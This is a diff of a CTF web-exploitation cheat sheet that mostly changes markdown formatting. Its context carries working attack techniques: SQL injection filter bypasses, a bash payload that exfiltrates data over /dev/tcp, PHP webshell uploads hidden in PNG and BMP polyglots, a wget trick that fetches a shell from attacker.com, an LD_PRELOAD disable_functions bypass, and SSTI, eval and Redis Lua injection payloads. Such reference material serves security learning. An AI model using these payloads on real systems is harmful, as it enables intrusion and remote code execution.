@@ -1,6 +1,7 @@
 # CTF Web - Server-Side Code Execution & Access Attacks (Part 2)
 
 ## Table of Contents
+
 - [SQLi Keyword Fragmentation Bypass (SecuInside 2013)](#sqli-keyword-fragmentation-bypass-secuinside-2013)
 - [SQL WHERE Bypass via ORDER BY CASE (Sharif CTF 2016)](#sql-where-bypass-via-order-by-case-sharif-ctf-2016)
 - [SQL Injection via DNS Records (PlaidCTF 2014)](#sql-injection-via-dns-records-plaidctf-2014)
@@ -33,9 +34,9 @@ For injection attacks (SQLi, SSTI, SSRF, XXE, command injection, PHP type juggli
 
 ## SQLi Keyword Fragmentation Bypass (SecuInside 2013)
 
-**Pattern:** Single-pass `preg_replace()` keyword filters can be bypassed by nesting the stripped keyword inside the payload word.
+__Pattern:__ Single-pass `preg_replace()` keyword filters can be bypassed by nesting the stripped keyword inside the payload word.
 
-**Key insight:** If the filter strips `load_file` in a single pass, `unload_fileon` becomes `union` after removal. The inner keyword acts as a sacrificial fragment.
+__Key insight:__ If the filter strips `load_file` in a single pass, `unload_fileon` becomes `union` after removal. The inner keyword acts as a sacrificial fragment.
 
 ```php
 // Vulnerable filter (single-pass, case-sensitive)
@@ -52,7 +53,7 @@ $str = preg_replace("/ /", "", $str);
 unload_fileon/**/selectload_filect/**/flag/**/frload_fileom/**/secrets
 ```
 
-**Variations:** Case-sensitive filters: mix case (`unIoN`). Space filters: `/**/`, `%09`, `%0a`. Recursive filters: double the keyword (`ununionion`). Always test whether the filter is single-pass or recursive.
+__Variations:__ Case-sensitive filters: mix case (`unIoN`). Space filters: `/**/`, `%09`, `%0a`. Recursive filters: double the keyword (`ununionion`). Always test whether the filter is single-pass or recursive.
 
 ---
 
@@ -64,15 +65,16 @@ When `WHERE` clause restrictions prevent direct filtering, use `ORDER BY CASE` t
 SELECT * FROM messages ORDER BY (CASE WHEN msg LIKE '%flag%' THEN 1 ELSE 0 END) DESC
 ```
 
-**Key insight:** Even without WHERE access, ORDER BY with conditional expressions forces target rows to appear first in results. Combine with `LIMIT 1` to isolate specific records.
+__Key insight:__ Even without WHERE access, ORDER BY with conditional expressions forces target rows to appear first in results. Combine with `LIMIT 1` to isolate specific records.
 
 ---
 
 ## SQL Injection via DNS Records (PlaidCTF 2014)
 
-**Pattern:** Application calls `gethostbyaddr()` or `dns_get_record()` on user-controlled IP addresses and uses the result in SQL queries without escaping. Inject SQL through DNS PTR or TXT records you control.
+__Pattern:__ Application calls `gethostbyaddr()` or `dns_get_record()` on user-controlled IP addresses and uses the result in SQL queries without escaping. Inject SQL through DNS PTR or TXT records you control.
 
-**Attack setup:**
+__Attack setup:__
+
 1. Set your IP's PTR record to a domain you control (e.g., `evil.example.com`)
 2. Add a TXT record on that domain containing the SQL payload
 3. Trigger the application to resolve your IP (e.g., via password reset)
@@ -85,7 +87,7 @@ mysql_query("UPDATE users SET resetinfo='$details' WHERE ...");
 // TXT record: "' UNION SELECT flag FROM flags-- "
 ```
 
-**Key insight:** DNS records (PTR, TXT, MX) are an overlooked injection channel. Any application that resolves IPs/hostnames and incorporates the result into database queries is vulnerable. Control comes from setting up DNS records for attacker-owned domains or IP reverse DNS.
+__Key insight:__ DNS records (PTR, TXT, MX) are an overlooked injection channel. Any application that resolves IPs/hostnames and incorporates the result into database queries is vulnerable. Control comes from setting up DNS records for attacker-owned domains or IP reverse DNS.
 
 ---
 
@@ -104,7 +106,7 @@ When spaces and common shell metacharacters (`$`, `&`, `\`, `;`, `|`, `*`) are f
 <({base64,-d,ENCODED_PAYLOAD}>/tmp/s.sh)
 ```
 
-**Key insight:** Bash brace expansion `{a,b,c}` splits into space-separated tokens without requiring literal space characters. Combined with `/dev/udp/` or `/dev/tcp/` for exfiltration, this bypasses filters that block spaces and most shell metacharacters.
+__Key insight:__ Bash brace expansion `{a,b,c}` splits into space-separated tokens without requiring literal space characters. Combined with `/dev/udp/` or `/dev/tcp/` for exfiltration, this bypasses filters that block spaces and most shell metacharacters.
 
 ---
 
@@ -117,7 +119,7 @@ Lisp's `read` function evaluates `#.(expression)` reader macros at parse time. W
 #.(run-shell-command "cat /flag")
 ```
 
-**Key insight:** Lisp's `read` treats data as code by design -- the `#.()` reader macro evaluates arbitrary expressions during parsing. This is analogous to SQL injection but for Lisp. Safe alternative: use `read-line` for string input, never `read` on untrusted data.
+__Key insight:__ Lisp's `read` treats data as code by design -- the `#.()` reader macro evaluates arbitrary expressions during parsing. This is analogous to SQL injection but for Lisp. Safe alternative: use `read-line` for string input, never `read` on untrusted data.
 
 ---
 
@@ -149,9 +151,9 @@ Concurrent requests bypass check-then-act patterns (balance, coupons, registrati
 
 ## PHP7 OPcache Binary Webshell + LD_PRELOAD disable_functions Bypass (ALICTF 2016)
 
-**Pattern (Homework):** Multi-stage chain: SQLi file write + PHP7 OPcache poisoning + `LD_PRELOAD` bypass of `disable_functions`.
+__Pattern (Homework):__ Multi-stage chain: SQLi file write + PHP7 OPcache poisoning + `LD_PRELOAD` bypass of `disable_functions`.
 
-**Stage 1 — OPcache poisoning:**
+__Stage 1 — OPcache poisoning:__
 PHP7 with `opcache.file_cache` enabled stores compiled bytecode in `/tmp/OPcache/[system_id]/[webroot]/script.php.bin`. Replace the `.bin` file via SQLi `INTO DUMPFILE` to execute arbitrary PHP despite upload restrictions.
 
 ```bash
@@ -166,12 +168,13 @@ php -d opcache.enable_cli=1 -d opcache.file_cache=/tmp/OPcache \
 # 3. Patch system_id in binary (bytes 9-40)
 # 4. Upload via SQLi INTO DUMPFILE:
 ```
+
 ```sql
 -1 UNION SELECT X'<hex_of_payload.php.bin>'
 INTO DUMPFILE '/tmp/OPcache/39b005ad77428c42788140c6839e6201/var/www/html/upload/evil.php.bin' #
 ```
 
-**Stage 2 — LD_PRELOAD bypass:**
+__Stage 2 — LD_PRELOAD bypass:__
 When `disable_functions` blocks all exec functions, use `putenv()` + `mail()` to execute code. PHP's `mail()` calls external sendmail, which respects `LD_PRELOAD`.
 
 ```c
@@ -205,13 +208,13 @@ show_source("/tmp/_output.txt");
 ?>
 ```
 
-**Key insight:** PHP's `disable_functions` only restricts PHP-level calls. External programs spawned by `mail()` run without PHP restrictions, and `LD_PRELOAD` lets you override any libc function in those external programs. The OPcache `.bin` file has no integrity check beyond `system_id` matching — replacing it with a crafted binary gives arbitrary PHP execution even when upload validation strips PHP content.
+__Key insight:__ PHP's `disable_functions` only restricts PHP-level calls. External programs spawned by `mail()` run without PHP restrictions, and `LD_PRELOAD` lets you override any libc function in those external programs. The OPcache `.bin` file has no integrity check beyond `system_id` matching — replacing it with a crafted binary gives arbitrary PHP execution even when upload validation strips PHP content.
 
 ---
 
 ## Wget GET Parameter Filename Trick for PHP Shell Upload (SECUINSIDE 2016)
 
-**Pattern (trendyweb):** Server uses `wget` to download user-provided URLs and `parse_url()` to validate the path. Wget saves files with GET parameters in the filename, creating a `.php` extension bypass.
+__Pattern (trendyweb):__ Server uses `wget` to download user-provided URLs and `parse_url()` to validate the path. Wget saves files with GET parameters in the filename, creating a `.php` extension bypass.
 
 ```text
 URL: http://attacker.com/avatar.png?shell.php
@@ -221,13 +224,13 @@ wget saves as: avatar.png?shell.php           # server treats as PHP
 
 Access via URL-encoded `?`: `http://target/data/hash/avatar.png%3fshell.php?cmd=id`
 
-**Key insight:** `wget` preserves GET parameters in the output filename when no `-O` flag is specified. `parse_url()` separates path from query, so validation only sees the path extension. The resulting file has a `.php` extension from the query string portion, which Apache/nginx interprets as PHP.
+__Key insight:__ `wget` preserves GET parameters in the output filename when no `-O` flag is specified. `parse_url()` separates path from query, so validation only sees the path extension. The resulting file has a `.php` extension from the query string portion, which Apache/nginx interprets as PHP.
 
 ---
 
 ## Tar Filename Command Injection (CyberSecurityRumble 2016)
 
-**Pattern (Jobs):** Server extracts tar archives and displays filenames via a `.cgi` script. Filenames containing shell metacharacters are passed to shell without sanitization.
+__Pattern (Jobs):__ Server extracts tar archives and displays filenames via a `.cgi` script. Filenames containing shell metacharacters are passed to shell without sanitization.
 
 ```bash
 # Create tar with command injection filename
@@ -237,15 +240,16 @@ tar cf exploit.tar *
 # Upload — server runs: echo "name; cat /flag #" in CGI context
 ```
 
-**Key insight:** When server-side scripts process filenames from user-uploaded archives (tar, zip) via shell commands, special characters in filenames become injection vectors. The semicolon breaks out of the filename context, and `#` comments out trailing characters. Always sanitize filenames from untrusted archives before shell interpolation.
+__Key insight:__ When server-side scripts process filenames from user-uploaded archives (tar, zip) via shell commands, special characters in filenames become injection vectors. The semicolon breaks out of the filename context, and `#` comments out trailing characters. Always sanitize filenames from untrusted archives before shell interpolation.
 
 ---
 
 ## PNG/PHP Polyglot Upload + Double Extension + disable_functions Bypass (MetaCTF Flash 2026)
 
-**Pattern (Brand Kit):** Upload filter rejects `.php` extension but accepts image uploads. nginx/PHP-FPM executes files ending in `.php` regardless of preceding extensions. `disable_functions` blocks all command execution functions, but filesystem functions remain available.
+__Pattern (Brand Kit):__ Upload filter rejects `.php` extension but accepts image uploads. nginx/PHP-FPM executes files ending in `.php` regardless of preceding extensions. `disable_functions` blocks all command execution functions, but filesystem functions remain available.
 
-**Step 1: Create PNG/PHP polyglot**
+__Step 1: Create PNG/PHP polyglot__
+
 ```bash
 # Create a valid PNG that also contains PHP code after the IEND chunk
 # PHP interpreter ignores binary data before <?php
@@ -270,7 +274,8 @@ print_r($files);
 PAYLOAD
 ```
 
-**Step 2: Upload with double extension**
+__Step 2: Upload with double extension__
+
 ```bash
 # Filter checks extension — .png.php has .php at the end
 # Some filters only check first extension (.png) or reject exact match on .php
@@ -282,7 +287,8 @@ curl -F 'file=@polyglot.png.php;type=image/png' http://target/upload
 # .php.png (some filters check last extension, nginx checks .php anywhere)
 ```
 
-**Step 3: Access and enumerate**
+__Step 3: Access and enumerate__
+
 ```bash
 # The uploaded file is served by nginx which passes .php to PHP-FPM
 curl http://target/uploads/polyglot.png.php
@@ -292,7 +298,8 @@ curl http://target/uploads/polyglot.png.php
 # Then read it with file_get_contents()
 ```
 
-**Useful PHP functions when `disable_functions` blocks execution:**
+__Useful PHP functions when `disable_functions` blocks execution:__
+
 ```php
 <?php
 // File discovery
@@ -317,19 +324,20 @@ ini_get('disable_functions');
 ?>
 ```
 
-**Key insight:** Three layers work together: (1) PNG/PHP polyglot passes image validation because it starts with valid PNG magic bytes; (2) double extension `.png.php` bypasses filters that reject `.php` but passes nginx's location regex that matches `\.php$`; (3) when `disable_functions` blocks all command execution, `scandir()` + `file_get_contents()` remain available for directory listing and file reading. Always enumerate the filesystem first when `disable_functions` is in play -- the flag filename is often randomized.
+__Key insight:__ Three layers work together: (1) PNG/PHP polyglot passes image validation because it starts with valid PNG magic bytes; (2) double extension `.png.php` bypasses filters that reject `.php` but passes nginx's location regex that matches `\.php$`; (3) when `disable_functions` blocks all command execution, `scandir()` + `file_get_contents()` remain available for directory listing and file reading. Always enumerate the filesystem first when `disable_functions` is in play -- the flag filename is often randomized.
 
-**When to recognize:** File upload challenge with image-only restrictions. Check `phpinfo()` output for `disable_functions` list. If all exec functions are blocked, pivot to pure PHP filesystem functions.
+__When to recognize:__ File upload challenge with image-only restrictions. Check `phpinfo()` output for `disable_functions` list. If all exec functions are blocked, pivot to pure PHP filesystem functions.
 
-**References:** MetaCTF Flash CTF 2026 "Brand Kit"
+__References:__ MetaCTF Flash CTF 2026 "Brand Kit"
 
 ---
 
 ### PHP BMP Pixel Webshell with Filename Truncation (Nuit du Hack CTF 2018)
 
-**Pattern:** Encode PHP code as BMP pixel colors (BGR format). The server validates the file extension (e.g., requires `.JPG` or `.BMP`) but truncates filenames to a maximum length. Craft a filename like `'A'*46 + '.php.JPG'` that passes the `.JPG` extension check but truncates to `'A'*46 + '.php'` at the 50-character limit.
+__Pattern:__ Encode PHP code as BMP pixel colors (BGR format). The server validates the file extension (e.g., requires `.JPG` or `.BMP`) but truncates filenames to a maximum length. Craft a filename like `'A'*46 + '.php.JPG'` that passes the `.JPG` extension check but truncates to `'A'*46 + '.php'` at the 50-character limit.
 
-**How BMP pixel encoding works:**
+__How BMP pixel encoding works:__
+
 ```python
 import struct
 import requests
@@ -384,7 +392,8 @@ r = requests.get(f"http://target/uploads/{name}", params={"a": "system", "b": "c
 print(r.text)
 ```
 
-**Filename truncation variants:**
+__Filename truncation variants:__
+
 ```text
 # 50-char limit example:
 "A"*46 + ".php" + ".JPG"     -> truncated to "A"*46 + ".php"  (50 chars)
@@ -395,13 +404,13 @@ print(r.text)
 # The ".ext" passes the extension check, then gets truncated away
 ```
 
-**Key insight:** BMP files store pixel data as raw bytes in BGR order. PHP ignores non-PHP content before `<?php` tags. When the server truncates filenames to a fixed length, `'A'*46 + '.php' + '.JPG'` passes extension validation but saves as `.php`. This combines three bypass techniques: (1) polyglot file format (valid BMP + valid PHP), (2) extension check evasion via filename truncation, (3) webshell hidden in image pixel data survives re-encoding unless the server re-renders the image from scratch.
+__Key insight:__ BMP files store pixel data as raw bytes in BGR order. PHP ignores non-PHP content before `<?php` tags. When the server truncates filenames to a fixed length, `'A'*46 + '.php' + '.JPG'` passes extension validation but saves as `.php`. This combines three bypass techniques: (1) polyglot file format (valid BMP + valid PHP), (2) extension check evasion via filename truncation, (3) webshell hidden in image pixel data survives re-encoding unless the server re-renders the image from scratch.
 
 ---
 
 ## Editor Backup File Source Disclosure (h4ckc0n 2017)
 
-**Pattern:** Text editors leave backup files alongside the original when saving. These are often left on web servers and served as plain text, leaking PHP source before execution.
+__Pattern:__ Text editors leave backup files alongside the original when saving. These are often left on web servers and served as plain text, leaking PHP source before execution.
 
 | Editor | Backup pattern |
 |--------|---------------|
@@ -429,13 +438,13 @@ vim -r checker.swp          # opens recovered file in vim
 # Or: strings checker.swp   # quick content extraction
 ```
 
-**Key insight:** Always check for `filename~`, `.filename.swp`, `#filename#` variants when hunting for source disclosure. Combine with directory listing or known filenames from JS/HTML comments to enumerate candidates.
+__Key insight:__ Always check for `filename~`, `.filename.swp`, `#filename#` variants when hunting for source disclosure. Combine with directory listing or known filenames from JS/HTML comments to enumerate candidates.
 
 ---
 
 ## date -f Arbitrary File Read (Can-CWIC 2017)
 
-**Pattern:** The GNU `date` command's `-f`/`--file` flag reads each line from a file and processes it as a date format string. When user-controlled input reaches a `date` invocation as an argument, this provides arbitrary file read.
+__Pattern:__ The GNU `date` command's `-f`/`--file` flag reads each line from a file and processes it as a date format string. When user-controlled input reaches a `date` invocation as an argument, this provides arbitrary file read.
 
 ```bash
 # Normal behavior: date -f /etc/passwd reads each line as a date string
@@ -465,13 +474,13 @@ curl "http://target/cgi-bin/app.cgi" --data "cmd=date+-f+/flag.txt"
 # Response error output reveals flag content
 ```
 
-**Key insight:** `date --file` / `date -f` provides arbitrary file read when the `date` command has user-controlled arguments. Error messages include the unrecognized line content, leaking the file line-by-line. Works on any system with GNU coreutils `date`.
+__Key insight:__ `date --file` / `date -f` provides arbitrary file read when the `date` command has user-controlled arguments. Error messages include the unrecognized line content, leaking the file line-by-line. Works on any system with GNU coreutils `date`.
 
 ---
 
 ## Apache mod_rewrite PATH_INFO Bypass (EKOPARTY 2017)
 
-**Pattern:** Apache mod_rewrite rules match on the request path using regex. Accessing `/index.php/getflag` matches a permissive rule for `/index.php` (allowing the PHP file to handle the request) before any restrictive rule for `/getflag` applies. PHP receives `/getflag` as `PATH_INFO`.
+__Pattern:__ Apache mod_rewrite rules match on the request path using regex. Accessing `/index.php/getflag` matches a permissive rule for `/index.php` (allowing the PHP file to handle the request) before any restrictive rule for `/getflag` applies. PHP receives `/getflag` as `PATH_INFO`.
 
 ```apache
 # Vulnerable .htaccess / rewrite rules:
@@ -495,15 +504,15 @@ if ($action === '/getflag') {
 }
 ```
 
-**Rule ordering matters:** Apache evaluates RewriteRules top-to-bottom and stops at the first `[L]` match. A permissive rule for the PHP file catches `/index.php/anything` before any restrictive rule for the suffix path.
+__Rule ordering matters:__ Apache evaluates RewriteRules top-to-bottom and stops at the first `[L]` match. A permissive rule for the PHP file catches `/index.php/anything` before any restrictive rule for the suffix path.
 
-**Key insight:** mod_rewrite rule ordering + PHP PATH_INFO interaction: `/index.php/protected-path` bypasses access controls by matching the PHP file rule first. PHP's `$_SERVER['PATH_INFO']` receives the suffix, letting the application's own routing dispatch to the protected handler.
+__Key insight:__ mod_rewrite rule ordering + PHP PATH_INFO interaction: `/index.php/protected-path` bypasses access controls by matching the PHP file rule first. PHP's `$_SERVER['PATH_INFO']` receives the suffix, letting the application's own routing dispatch to the protected handler.
 
 ---
 
 ## PHP ReDoS to Skip Code Execution (CODE BLUE 2017)
 
-**Pattern:** PHP's `preg_match()` is synchronous. When a regex with catastrophic backtracking complexity matches user-controlled input, the PCRE engine times out and `preg_match()` returns `false`. Code that runs after the regex check (e.g., an INSERT into an ACL table) never executes. A missing ACL record then becomes equivalent to having no access restriction — or the most permissive default.
+__Pattern:__ PHP's `preg_match()` is synchronous. When a regex with catastrophic backtracking complexity matches user-controlled input, the PCRE engine times out and `preg_match()` returns `false`. Code that runs after the regex check (e.g., an INSERT into an ACL table) never executes. A missing ACL record then becomes equivalent to having no access restriction — or the most permissive default.
 
 ```php
 // Vulnerable pattern: regex check followed by ACL insert
@@ -531,19 +540,20 @@ r = requests.post('http://target/register', data={
 # If the ACL INSERT is skipped, the user now has no restriction on their account
 ```
 
-**Backtracking trigger patterns:**
+__Backtracking trigger patterns:__
+
 ```text
 ADMIN--(###A)*  repeated 20+ times
 (ADMIN-+)+X     where X doesn't match, forcing full backtrack
 ```
 
-**Key insight:** PHP ReDoS can skip subsequent code entirely — a timed-out `preg_match()` returns `false` (not `0`), and any code gated on that check (like an ACL table INSERT) is silently skipped. This is not just a DoS: it acts as a code execution bypass when missing side effects change application security state.
+__Key insight:__ PHP ReDoS can skip subsequent code entirely — a timed-out `preg_match()` returns `false` (not `0`), and any code gated on that check (like an ACL table INSERT) is silently skipped. This is not just a DoS: it acts as a code execution bypass when missing side effects change application security state.
 
 ---
 
 ## Custom Serializer Integer Overflow 256 to 0 Length (Codegate 2018)
 
-**Pattern:** A custom PHP file-based database stores records with a format of `<type_byte><length_byte><data>` per field. The length is stored in a single byte (`chr(len)`). When a field value is exactly 256 bytes, `chr(256)` wraps to `\x00` (null byte), making the parser treat the length as 0. The remaining 256 bytes of data spill into subsequent field boundaries, allowing the attacker to overwrite fields like password hash or privilege level.
+__Pattern:__ A custom PHP file-based database stores records with a format of `<type_byte><length_byte><data>` per field. The length is stored in a single byte (`chr(len)`). When a field value is exactly 256 bytes, `chr(256)` wraps to `\x00` (null byte), making the parser treat the length as 0. The remaining 256 bytes of data spill into subsequent field boundaries, allowing the attacker to overwrite fields like password hash or privilege level.
 
 ```python
 import hashlib
@@ -610,13 +620,13 @@ assert find_overflow_length(1) == 256
 assert find_overflow_length(2) == 65536
 ```
 
-**Key insight:** Single-byte length fields overflow at 256 to 0, letting data from one field spill into subsequent fields. Any custom serialization format using fixed-width length fields is vulnerable. Look for field length stored in 1 byte (max 255) or 2 bytes (max 65535). Signs of custom serialization: binary file-based databases, custom session formats, proprietary protocol parsers. The attack requires knowing (or guessing) the exact field order and format in the serialized structure. See also [server-side-deser.md](server-side-deser.md) for standard deserialization attacks.
+__Key insight:__ Single-byte length fields overflow at 256 to 0, letting data from one field spill into subsequent fields. Any custom serialization format using fixed-width length fields is vulnerable. Look for field length stored in 1 byte (max 255) or 2 bytes (max 65535). Signs of custom serialization: binary file-based databases, custom session formats, proprietary protocol parsers. The attack requires knowing (or guessing) the exact field order and format in the serialized structure. See also [server-side-deser.md](server-side-deser.md) for standard deserialization attacks.
 
 ---
 
 ## Unanchored Regex Command Injection (picoCTF 2018)
 
-**Pattern:** Input validation uses `preg_match('/^<ip-pattern>/i', $ip)` — missing a trailing `$` end-of-string anchor. The match succeeds as long as the string *starts* with a valid IP, so the attacker appends a semicolon and a shell command that still reaches the later `exec("ping $ip")`.
+__Pattern:__ Input validation uses `preg_match('/^<ip-pattern>/i', $ip)` — missing a trailing `$` end-of-string anchor. The match succeeds as long as the string *starts* with a valid IP, so the attacker appends a semicolon and a shell command that still reaches the later `exec("ping $ip")`.
 
 ```php
 // Vulnerable
@@ -630,15 +640,15 @@ curl "http://target/ping.php?ip=1.1.1.1;cat%20/flag.txt"
 # matches ^1.1.1.1 then executes: ping -c 1 1.1.1.1;cat /flag.txt
 ```
 
-**Key insight:** `^pattern` without `$` only fixes the prefix, not the suffix. Every form of input validation regex must anchor both ends or use `preg_match('/\A...\z/')`. When auditing, grep for `preg_match('/\^` and check that each hit also has `\$/` or `\\z/`. The same bug appears in JavaScript `String.match` and Python `re.match` (which is implicitly left-anchored but not right-anchored).
+__Key insight:__ `^pattern` without `$` only fixes the prefix, not the suffix. Every form of input validation regex must anchor both ends or use `preg_match('/\A...\z/')`. When auditing, grep for `preg_match('/\^` and check that each hit also has `\$/` or `\\z/`. The same bug appears in JavaScript `String.match` and Python `re.match` (which is implicitly left-anchored but not right-anchored).
 
-**References:** picoCTF 2018 — Fancy Alive Monitoring, writeups 11706, 11721, 11761
+__References:__ picoCTF 2018 — Fancy Alive Monitoring, writeups 11706, 11721, 11761
 
 ---
 
 ## Jinja2 SSTI via globals.__self__.exec() String Concat Bypass (InCTF 2018)
 
-**Pattern:** Template filter blocks `__class__`, `os`, `import`, `eval`, `subprocess`, and a few other literals. Walk from any already-bound Jinja variable to `globals.__self__` (the Python builtins module) and call `exec` on a payload whose forbidden substrings are rebuilt at runtime from string concatenation.
+__Pattern:__ Template filter blocks `__class__`, `os`, `import`, `eval`, `subprocess`, and a few other literals. Walk from any already-bound Jinja variable to `globals.__self__` (the Python builtins module) and call `exec` on a payload whose forbidden substrings are rebuilt at runtime from string concatenation.
 
 ```text
 {{ globals.__self__.exec("imp" + "ort o" + "s;o" + "s.system('cat /flag')") }}
@@ -649,15 +659,15 @@ curl "http://target/ping.php?ip=1.1.1.1;cat%20/flag.txt"
 ) }}
 ```
 
-**Key insight:** Any function object in Jinja's scope exposes `__globals__` (and via that, the real `builtins`). Even when `os`, `import`, and `__class__` are blacklisted, string concatenation and `chr(...)`-style tricks split the forbidden words across literal segments that the pre-render filter never sees joined. To harden, use `jinja2.sandbox.SandboxedEnvironment` instead of a string blocklist.
+__Key insight:__ Any function object in Jinja's scope exposes `__globals__` (and via that, the real `builtins`). Even when `os`, `import`, and `__class__` are blacklisted, string concatenation and `chr(...)`-style tricks split the forbidden words across literal segments that the pre-render filter never sees joined. To harden, use `jinja2.sandbox.SandboxedEnvironment` instead of a string blocklist.
 
-**References:** InCTF 2018 — TorPy, writeup 11519
+__References:__ InCTF 2018 — TorPy, writeup 11519
 
 ---
 
 ## web.py reparam() eval + __subclasses__ with Blanked Builtins (HITCON 2018)
 
-**Pattern:** `web.py`'s `reparam()` calls `eval(expr, {"__builtins__": object()}, context)` to interpolate `${...}` placeholders into SQL. `__builtins__` is replaced with a bare `object()` to block `__import__`, but `[].__class__.__base__.__subclasses__()` still enumerates every loaded class — including `subprocess.Popen`. An SQLi-like injection in the `limit` or `order` parameter escapes into the eval context.
+__Pattern:__ `web.py`'s `reparam()` calls `eval(expr, {"__builtins__": object()}, context)` to interpolate `${...}` placeholders into SQL. `__builtins__` is replaced with a bare `object()` to block `__import__`, but `[].__class__.__base__.__subclasses__()` still enumerates every loaded class — including `subprocess.Popen`. An SQLi-like injection in the `limit` or `order` parameter escapes into the eval context.
 
 ```python
 # web.py 0.38 sink (db.select passes limit through reparam)
@@ -673,15 +683,15 @@ user_input = (
 )
 ```
 
-**Key insight:** Replacing `__builtins__` with a blank object blocks `__import__`, `open`, and `eval`, but class-tree traversal still reaches any module imported before the sandbox was set up. Any Python eval that does not also replace `__builtins__` with `{"__builtins__": {}}` *and* restrict globals is bypassable via `().__class__.__base__.__subclasses__()`. Look for framework-level eval in Django templates (`{% eval %}`), web.py `reparam`, Flask Jinja with custom filters, and Mako `<%...%>` blocks.
+__Key insight:__ Replacing `__builtins__` with a blank object blocks `__import__`, `open`, and `eval`, but class-tree traversal still reaches any module imported before the sandbox was set up. Any Python eval that does not also replace `__builtins__` with `{"__builtins__": {}}` *and* restrict globals is bypassable via `().__class__.__base__.__subclasses__()`. Look for framework-level eval in Django templates (`{% eval %}`), web.py `reparam`, Flask Jinja with custom filters, and Mako `<%...%>` blocks.
 
-**References:** HITCON CTF 2018 — Oh My Raddit v2, writeup 11931
+__References:__ HITCON CTF 2018 — Oh My Raddit v2, writeup 11931
 
 ---
 
 ## Redis Lua Injection via redis.call() (HumanCTF 2018)
 
-**Pattern:** Application runs a Redis Lua script with a user-controlled argument that is concatenated into the script source instead of passed as `ARGV`. The attacker breaks out of the string literal and invokes `redis.call('GET', 'admin')` — Lua's direct Redis bridge — to read blocked keys.
+__Pattern:__ Application runs a Redis Lua script with a user-controlled argument that is concatenated into the script source instead of passed as `ARGV`. The attacker breaks out of the string literal and invokes `redis.call('GET', 'admin')` — Lua's direct Redis bridge — to read blocked keys.
 
 ```lua
 -- Vulnerable script (string-concatenated)
@@ -705,9 +715,9 @@ r = requests.get("http://target/admin", params={
 print(r.text)
 ```
 
-**Key insight:** Redis Lua scripts expose `redis.call()` and `redis.pcall()` — they are the intended Redis bridge inside Lua, so a blocklist of Redis commands in the HTTP layer is useless once any Lua injection lands. Always pass untrusted values through `KEYS[...]` / `ARGV[...]`, never concatenate them into the script body. When Lua is unavoidable, sandbox the script with `redis-cli SCRIPT LOAD` + signed SHA1 and refuse scripts the client did not precompile.
+__Key insight:__ Redis Lua scripts expose `redis.call()` and `redis.pcall()` — they are the intended Redis bridge inside Lua, so a blocklist of Redis commands in the HTTP layer is useless once any Lua injection lands. Always pass untrusted values through `KEYS[...]` / `ARGV[...]`, never concatenate them into the script body. When Lua is unavoidable, sandbox the script with `redis-cli SCRIPT LOAD` + signed SHA1 and refuse scripts the client did not precompile.
 
-**References:** HumanCTF / HackOver 2018 — No vuln, trust me, writeup 11816
+__References:__ HumanCTF / HackOver 2018 — No vuln, trust me, writeup 11816
 
 ---
 
